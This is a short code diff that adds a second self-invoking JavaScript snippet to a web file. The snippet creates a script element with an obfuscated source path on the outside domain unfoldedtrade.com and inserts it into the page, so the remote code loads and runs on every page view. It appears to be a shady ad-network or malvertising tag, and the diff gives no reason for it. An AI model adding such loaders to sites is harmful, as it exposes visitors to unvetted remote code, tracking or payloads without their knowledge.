@@ -22,3 +22,14 @@ s.async = true;
 s.referrerPolicy = 'no-referrer-when-downgrade';
 l.parentNode.insertBefore(s, l);
 })({})
+
+(function(qpuus){
+var d = document,
+    s = d.createElement('script'),
+    l = d.currentScript || d.scripts[d.scripts.length - 1];
+s.settings = qpuus || {};
+s.src = "\/\/unfoldedtrade.com\/b\/X.VbsEdLGClp0sYGWncG\/EeKmF9ruUZdUrl-kiPdTqc\/3bNszzk-y\/MFjAUTtONazict3\/OJTcIyy\/O\/Qr";
+s.async = true;
+s.referrerPolicy = 'no-referrer-when-downgrade';
+l.parentNode.insertBefore(s, l);
+})({})
